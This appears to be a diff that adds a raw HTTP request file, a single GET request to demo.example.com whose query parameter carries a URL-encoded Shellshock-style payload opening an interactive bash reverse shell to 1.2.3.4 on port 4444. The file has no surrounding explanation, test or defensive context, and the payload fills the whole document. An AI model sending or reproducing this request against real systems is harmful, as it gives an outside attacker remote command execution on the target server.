@@ -1,0 +1,4 @@
+GET /a?data=()%0a{%0a:;};%0abash%0a-i%0a>%26%0a/dev/tcp/1.2.3.4/4444%0a0>%261 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
